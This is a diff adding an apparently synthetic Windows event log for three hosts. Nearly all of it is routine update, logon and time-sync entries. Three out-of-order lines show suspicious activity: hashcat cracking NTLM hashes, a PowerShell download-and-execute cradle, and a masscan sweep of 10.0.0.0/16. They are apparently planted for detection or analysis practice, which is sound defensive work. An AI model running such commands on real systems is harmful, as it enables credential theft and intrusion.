@@ -1,0 +1,123 @@
+Nov 30 09:01:08 WIN-WS07 Service_Control_Manager[3230]: The Windows Update service entered the running state.
+Nov 30 09:01:19 WIN-WS07 Microsoft-Windows-Winlogon[5765]: User logon notification for customer experience program
+Nov 30 09:02:10 WIN-WS07 Service_Control_Manager[31870]: The Windows Update service entered the running state.
+Nov 30 09:02:29 WIN-WS07 Microsoft-Windows-Winlogon[15890]: User logon notification for customer experience program
+Nov 30 09:03:47 WIN-WS12 Service_Control_Manager[7219]: The Windows Update service entered the running state.
+Nov 30 09:03:59 WIN-WS12 Microsoft-Windows-Winlogon[29377]: User logon notification for customer experience program
+Nov 30 09:04:03 WIN-WS12 Service_Control_Manager[29166]: The Windows Update service entered the running state.
+Nov 30 09:04:23 WIN-WS12 Microsoft-Windows-Winlogon[851]: User logon notification for customer experience program
+Nov 30 09:05:24 WIN-DC01 Service_Control_Manager[16237]: The Windows Update service entered the running state.
+Nov 30 09:05:44 WIN-DC01 Microsoft-Windows-Winlogon[21663]: User logon notification for customer experience program
+Nov 30 09:06:33 WIN-WS07 Service_Control_Manager[24674]: The Windows Update service entered the running state.
+Nov 30 09:06:43 WIN-WS07 Microsoft-Windows-Winlogon[10524]: User logon notification for customer experience program
+Nov 30 09:07:05 WIN-DC01 Service_Control_Manager[25022]: The Windows Update service entered the running state.
+Nov 30 09:07:09 WIN-DC01 Microsoft-Windows-Winlogon[26451]: User logon notification for customer experience program
+Nov 30 09:07:54 WIN-DC01 Service_Control_Manager[31279]: The Windows Update service entered the running state.
+Nov 30 09:08:11 WIN-DC01 Microsoft-Windows-Winlogon[20842]: User logon notification for customer experience program
+Nov 30 09:09:26 WIN-WS12 Service_Control_Manager[9214]: The Windows Update service entered the running state.
+Nov 30 09:09:35 WIN-WS12 Microsoft-Windows-Winlogon[1868]: User logon notification for customer experience program
+Nov 30 09:10:42 WIN-WS12 Service_Control_Manager[25324]: The Windows Update service entered the running state.
+Nov 30 09:10:53 WIN-WS12 Microsoft-Windows-Winlogon[1898]: User logon notification for customer experience program
+Nov 30 09:11:46 WIN-DC01 Service_Control_Manager[23393]: The Windows Update service entered the running state.
+Nov 30 09:11:52 WIN-DC01 Microsoft-Windows-Winlogon[22919]: User logon notification for customer experience program
+Nov 30 09:12:14 WIN-WS07 Service_Control_Manager[26631]: The Windows Update service entered the running state.
+Nov 30 09:12:23 WIN-WS07 Microsoft-Windows-Winlogon[25346]: User logon notification for customer experience program
+Nov 30 09:13:52 WIN-WS12 Service_Control_Manager[23165]: The Windows Update service entered the running state.
+Nov 30 09:14:01 WIN-WS12 Microsoft-Windows-Winlogon[7932]: User logon notification for customer experience program
+Nov 30 09:14:14 WIN-WS07 Service_Control_Manager[12833]: The Windows Update service entered the running state.
+Nov 30 09:14:28 WIN-WS07 Microsoft-Windows-Winlogon[7419]: User logon notification for customer experience program
+Nov 30 09:15:51 WIN-DC01 Service_Control_Manager[31638]: The Windows Update service entered the running state.
+Nov 30 09:16:06 WIN-DC01 Microsoft-Windows-Winlogon[31343]: User logon notification for customer experience program
+Nov 30 09:16:13 WIN-DC01 Service_Control_Manager[6373]: The Windows Update service entered the running state.
+Nov 30 09:16:15 WIN-DC01 Microsoft-Windows-Winlogon[24992]: User logon notification for customer experience program
+Nov 30 09:17:40 WIN-WS07 Service_Control_Manager[30830]: The Windows Update service entered the running state.
+Nov 30 09:17:48 WIN-WS07 Microsoft-Windows-Winlogon[14703]: User logon notification for customer experience program
+Nov 30 09:18:51 WIN-DC01 Service_Control_Manager[18646]: The Windows Update service entered the running state.
+Nov 30 09:19:06 WIN-DC01 Microsoft-Windows-Winlogon[10570]: User logon notification for customer experience program
+Nov 30 09:19:59 WIN-WS07 Service_Control_Manager[14545]: The Windows Update service entered the running state.
+Nov 30 09:20:13 WIN-WS07 Microsoft-Windows-Winlogon[31113]: User logon notification for customer experience program
+Nov 30 09:20:52 WIN-WS07 Service_Control_Manager[31525]: The Windows Update service entered the running state.
+Nov 30 09:21:04 WIN-WS07 Microsoft-Windows-Winlogon[26150]: User logon notification for customer experience program
+Nov 30 09:21:10 WIN-WS07 Service_Control_Manager[17732]: The Windows Update service entered the running state.
+Nov 30 09:21:15 WIN-WS07 Microsoft-Windows-Winlogon[27777]: User logon notification for customer experience program
+Nov 30 09:22:30 WIN-DC01 Service_Control_Manager[8670]: The Windows Update service entered the running state.
+Nov 30 09:22:43 WIN-DC01 Microsoft-Windows-Winlogon[22194]: User logon notification for customer experience program
+Nov 30 09:23:20 WIN-WS12 Service_Control_Manager[12279]: The Windows Update service entered the running state.
+Nov 30 09:23:22 WIN-WS12 Microsoft-Windows-Winlogon[20509]: User logon notification for customer experience program
+Nov 30 09:24:46 WIN-WS07 Service_Control_Manager[22714]: The Windows Update service entered the running state.
+Nov 30 09:24:51 WIN-WS07 Microsoft-Windows-Winlogon[5254]: User logon notification for customer experience program
+Nov 30 09:26:18 WIN-WS07 Service_Control_Manager[13047]: The Windows Update service entered the running state.
+Nov 30 09:26:37 WIN-WS07 Microsoft-Windows-Winlogon[6861]: User logon notification for customer experience program
+Nov 30 09:27:50 WIN-WS12 Service_Control_Manager[2822]: The Windows Update service entered the running state.
+Nov 30 09:28:05 WIN-WS12 Microsoft-Windows-Winlogon[29789]: User logon notification for customer experience program
+Nov 30 09:28:45 WIN-DC01 Service_Control_Manager[3139]: The Windows Update service entered the running state.
+Nov 30 09:28:53 WIN-DC01 Microsoft-Windows-Winlogon[30940]: User logon notification for customer experience program
+Nov 30 09:29:48 WIN-WS12 Service_Control_Manager[13717]: The Windows Update service entered the running state.
+Nov 30 09:29:57 WIN-WS12 Microsoft-Windows-Winlogon[31994]: User logon notification for customer experience program
+Nov 30 09:30:16 WIN-DC01 Service_Control_Manager[2734]: The Windows Update service entered the running state.
+Nov 30 09:30:25 WIN-DC01 Microsoft-Windows-Winlogon[9163]: User logon notification for customer experience program
+Nov 30 09:30:38 WIN-DC01 Service_Control_Manager[8799]: The Windows Update service entered the running state.
+Nov 30 09:30:55 WIN-DC01 Microsoft-Windows-Winlogon[11573]: User logon notification for customer experience program
+Nov 30 09:31:13 WIN-WS07 Service_Control_Manager[3508]: The Windows Update service entered the running state.
+Nov 30 09:31:19 WIN-WS07 Microsoft-Windows-Winlogon[14980]: User logon notification for customer experience program
+Nov 30 09:31:31 WIN-DC01 Service_Control_Manager[15792]: The Windows Update service entered the running state.
+Nov 30 09:31:34 WIN-DC01 Microsoft-Windows-Winlogon[23291]: User logon notification for customer experience program
+Nov 30 09:31:43 WIN-DC01 Service_Control_Manager[8196]: The Windows Update service entered the running state.
+Nov 30 09:31:55 WIN-DC01 Microsoft-Windows-Winlogon[18774]: User logon notification for customer experience program
+Nov 30 09:32:05 WIN-DC01 Service_Control_Manager[7908]: The Windows Update service entered the running state.
+Nov 30 09:32:10 WIN-DC01 Microsoft-Windows-Winlogon[3263]: User logon notification for customer experience program
+Nov 30 09:33:36 WIN-WS12 Service_Control_Manager[23111]: The Windows Update service entered the running state.
+Nov 30 09:33:53 WIN-WS12 Microsoft-Windows-Winlogon[13547]: User logon notification for customer experience program
+Nov 30 09:34:25 WIN-DC01 Service_Control_Manager[16415]: The Windows Update service entered the running state.
+Nov 30 09:34:31 WIN-DC01 Microsoft-Windows-Winlogon[11378]: User logon notification for customer experience program
+Nov 30 09:35:38 WIN-WS12 Service_Control_Manager[21768]: The Windows Update service entered the running state.
+Nov 30 09:35:56 WIN-WS12 Microsoft-Windows-Winlogon[25138]: User logon notification for customer experience program
+Nov 30 09:36:02 WIN-WS07 Service_Control_Manager[8762]: The Windows Update service entered the running state.
+Nov 30 09:36:18 WIN-WS07 Microsoft-Windows-Winlogon[24604]: User logon notification for customer experience program
+Nov 30 09:36:30 WIN-WS12 Service_Control_Manager[16693]: The Windows Update service entered the running state.
+Nov 30 09:36:43 WIN-WS12 Microsoft-Windows-Winlogon[4247]: User logon notification for customer experience program
+Nov 30 09:37:32 WIN-WS12 Service_Control_Manager[11763]: The Windows Update service entered the running state.
+Nov 30 09:37:42 WIN-WS12 Microsoft-Windows-Winlogon[18780]: User logon notification for customer experience program
+Nov 30 09:38:19 WIN-WS12 Service_Control_Manager[17366]: The Windows Update service entered the running state.
+Nov 30 09:38:26 WIN-WS12 Microsoft-Windows-Winlogon[4670]: User logon notification for customer experience program
+Nov 30 09:39:31 WIN-DC01 Service_Control_Manager[8540]: The Windows Update service entered the running state.
+Nov 30 09:39:47 WIN-DC01 Microsoft-Windows-Winlogon[25392]: User logon notification for customer experience program
+Nov 30 09:39:58 WIN-DC01 Service_Control_Manager[31145]: The Windows Update service entered the running state.
+Nov 30 09:40:13 WIN-DC01 Microsoft-Windows-Winlogon[21698]: User logon notification for customer experience program
+Nov 30 09:40:22 WIN-DC01 Service_Control_Manager[15603]: The Windows Update service entered the running state.
+Nov 30 09:40:34 WIN-DC01 Microsoft-Windows-Winlogon[2293]: User logon notification for customer experience program
+Nov 30 09:42:00 WIN-WS12 Service_Control_Manager[30330]: The Windows Update service entered the running state.
+Nov 30 09:42:08 WIN-WS12 Microsoft-Windows-Winlogon[28503]: User logon notification for customer experience program
+Nov 30 09:42:18 WIN-DC01 Service_Control_Manager[16443]: The Windows Update service entered the running state.
+Nov 30 09:42:36 WIN-DC01 Microsoft-Windows-Winlogon[23132]: User logon notification for customer experience program
+Nov 30 09:42:50 WIN-WS12 Service_Control_Manager[11554]: The Windows Update service entered the running state.
+Nov 30 09:43:06 WIN-WS12 Microsoft-Windows-Winlogon[2217]: User logon notification for customer experience program
+Nov 30 09:43:40 WIN-DC01 Service_Control_Manager[10542]: The Windows Update service entered the running state.
+Nov 30 09:43:47 WIN-DC01 Microsoft-Windows-Winlogon[25250]: User logon notification for customer experience program
+Nov 30 09:44:31 WIN-WS12 Service_Control_Manager[14595]: The Windows Update service entered the running state.
+Nov 30 09:44:46 WIN-WS12 Microsoft-Windows-Winlogon[17879]: User logon notification for customer experience program
+Nov 30 09:45:49 WIN-WS12 Service_Control_Manager[4936]: The Windows Update service entered the running state.
+Nov 30 09:46:07 WIN-WS12 Microsoft-Windows-Winlogon[20973]: User logon notification for customer experience program
+Nov 30 09:42:02 WIN-WS07 hashcat.exe[10832]: Session started, cracking ntlm hashes from dump.txt
+Nov 30 09:42:42 WIN-WS07 powershell.exe[17273]: Script block exec: IEX (New-Object Net.WebClient).DownloadString
+Nov 30 09:43:06 WIN-WS12 masscan.exe[7868]: Starting masscan 1.3 scan of 10.0.0.0/16
+Nov 30 09:44:30 WIN-WS12 Microsoft-Windows-Kernel-General[5454]: The system time was synchronized.
+Nov 30 09:45:23 WIN-WS12 Microsoft-Windows-Kernel-General[19754]: The system time was synchronized.
+Nov 30 09:45:34 WIN-DC01 Microsoft-Windows-Kernel-General[25966]: The system time was synchronized.
+Nov 30 09:46:32 WIN-DC01 Microsoft-Windows-Kernel-General[27236]: The system time was synchronized.
+Nov 30 09:48:00 WIN-WS07 Microsoft-Windows-Kernel-General[16406]: The system time was synchronized.
+Nov 30 09:49:26 WIN-WS12 Microsoft-Windows-Kernel-General[14387]: The system time was synchronized.
+Nov 30 09:50:54 WIN-DC01 Microsoft-Windows-Kernel-General[24742]: The system time was synchronized.
+Nov 30 09:51:17 WIN-WS07 Microsoft-Windows-Kernel-General[31147]: The system time was synchronized.
+Nov 30 09:52:10 WIN-DC01 Microsoft-Windows-Kernel-General[17283]: The system time was synchronized.
+Nov 30 09:53:25 WIN-WS07 Microsoft-Windows-Kernel-General[29927]: The system time was synchronized.
+Nov 30 09:54:26 WIN-WS07 Microsoft-Windows-Kernel-General[5130]: The system time was synchronized.
+Nov 30 09:55:56 WIN-WS07 Microsoft-Windows-Kernel-General[427]: The system time was synchronized.
+Nov 30 09:56:13 WIN-WS12 Microsoft-Windows-Kernel-General[26116]: The system time was synchronized.
+Nov 30 09:57:32 WIN-WS12 Microsoft-Windows-Kernel-General[5668]: The system time was synchronized.
+Nov 30 09:58:48 WIN-WS07 Microsoft-Windows-Kernel-General[21713]: The system time was synchronized.
+Nov 30 10:00:06 WIN-DC01 Microsoft-Windows-Kernel-General[13168]: The system time was synchronized.
+Nov 30 10:00:19 WIN-WS12 Microsoft-Windows-Kernel-General[3031]: The system time was synchronized.
+Nov 30 10:01:28 WIN-WS12 Microsoft-Windows-Kernel-General[8152]: The system time was synchronized.
+Nov 30 10:02:31 WIN-DC01 Microsoft-Windows-Kernel-General[18762]: The system time was synchronized.
+Nov 30 10:03:38 WIN-WS07 Microsoft-Windows-Kernel-General[28792]: The system time was synchronized.
